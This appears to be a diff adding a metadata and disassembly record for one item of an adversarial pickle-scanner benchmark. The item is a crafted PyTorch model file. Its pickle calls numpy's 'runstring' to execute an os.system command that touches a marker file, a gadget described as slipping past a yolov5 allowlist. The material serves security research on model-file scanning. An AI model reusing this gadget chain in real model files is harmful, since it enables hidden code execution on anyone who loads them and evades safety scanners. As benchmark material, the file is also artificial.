@@ -1,0 +1,46 @@
+# meta for t35_inpolicy_yolov5.pt
+benchmark_id:   54
+tier:           T3.5
+container_format: pt-zip
+attack_surface: S1
+marker:         /tmp/advbench_T35_yolov5_54
+gadget_chain:   runstring in data.pkl（不在 yolov5.json 白名单）
+collected_from: (newly built in place)
+collected_at:   2026-06-10T02:59:00.175988-04:00
+size_bytes:     731
+sha256:         25dd97d3ffcab801b5a09fc5c5638be4fe259d416d989745957a11eeda1539fe
+
+## file(1)
+/home/yu/pickle_research/results/adv_benchmark/T3.5/t35_inpolicy_yolov5.pt: Zip archive data, at least v0.0 to extract, compression method=store
+
+## pickletools (best-effort)
+
+[pickletools error] UnicodeDecodeError: 'utf-8' codec can't decode byte 0xd2 in position 15: invalid continuation byte
+
+## zip entries
+         123  base/data.pkl
+           6  base/byteorder
+           4  base/data/0
+           2  base/version
+          40  base/.data/serialization_id
+
+## inner pickle (best-effort)
+### inner: base/data.pkl
+    0: \x80 PROTO      4 Protocol version indicator.
+    2: \x95 FRAME      112 Indicate the beginning of a new frame.
+   11: \x8c SHORT_BINUNICODE 'numpy.testing._private.utils' Push a Python Unicode string object.
+   41: \x94 MEMOIZE    (as 0) Store the stack top into the memo.  The stack is not popped.
+   42: \x8c SHORT_BINUNICODE 'runstring' Push a Python Unicode string object.
+   53: \x94 MEMOIZE    (as 1)            Store the stack top into the memo.  The stack is not popped.
+   54: \x93 STACK_GLOBAL                 Push a global object (module.attr) on the stack.
+   55: \x94 MEMOIZE    (as 2)            Store the stack top into the memo.  The stack is not popped.
+   56: \x8c SHORT_BINUNICODE 'import os; os.system("touch /tmp/advbench_T35_yolov5_54")' Push a Python Unicode string object.
+  115: \x94 MEMOIZE    (as 3) Store the stack top into the memo.  The stack is not popped.
+  116: }    EMPTY_DICT        Push an empty dict.
+  117: \x94 MEMOIZE    (as 4) Store the stack top into the memo.  The stack is not popped.
+  118: \x86 TUPLE2            Build a two-tuple out of the top two items on the stack.
+  119: \x94 MEMOIZE    (as 5) Store the stack top into the memo.  The stack is not popped.
+  120: R    REDUCE            Push an object built from a callable and an argument tuple.
+  121: \x94 MEMOIZE    (as 6) Store the stack top into the memo.  The stack is not popped.
+  122: .    STOP              Stop the unpickling machine.
+highest protocol among opcodes = 4
